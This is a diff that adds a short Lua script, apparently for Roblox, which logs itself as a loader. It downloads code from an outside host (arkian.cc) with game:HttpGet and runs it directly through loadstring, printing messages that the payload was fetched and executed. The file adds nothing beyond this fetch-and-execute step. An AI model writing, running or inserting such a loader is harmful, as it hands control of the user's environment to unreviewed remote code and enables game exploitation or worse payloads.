@@ -1,0 +1,29 @@
+print("[Bowie] Initializing loader...")
+
+local loadstring_ = loadstring
+
+print("[arkian] Fetching payload from https://arkian.cc/adiksayo/index")
+
+local ok, result = pcall(function()
+	return game:HttpGet("https://arkian.cc/adiksayo/index")
+end)
+
+if not ok or (not result or #result == 0) then
+	warn("[Bowie] Failed to fetch payload.")
+else
+	print("[Bowie] Payload fetched successfully! (" .. #result .. " bytes)")
+	print("[Bowie] Executing payload...")
+
+	local chunk, v5 = loadstring_(result)
+
+	if chunk then
+		chunk()
+		print("[Bowie] Execution successful!")
+
+		return
+	else
+		warn("[Bowie] Execution error: " .. tostring(v5))
+
+		return
+	end
+end
